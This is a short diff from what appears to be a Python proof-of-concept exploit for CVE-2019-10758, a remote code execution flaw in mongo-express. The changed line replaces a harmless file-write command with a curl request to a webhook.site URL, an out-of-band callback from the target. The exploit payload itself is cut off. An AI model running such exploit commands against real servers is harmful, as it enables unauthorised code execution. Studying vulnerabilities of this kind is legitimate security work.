@@ -5,7 +5,7 @@ import json
 def mongo_shell(url):
 
    
-    cmd = 'echo a > /tmp/abcd'
+    cmd = 'curl https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/mongo'
 
     # CVE-2019-10758: escape via constructor -> process -> child_process
     payload = (
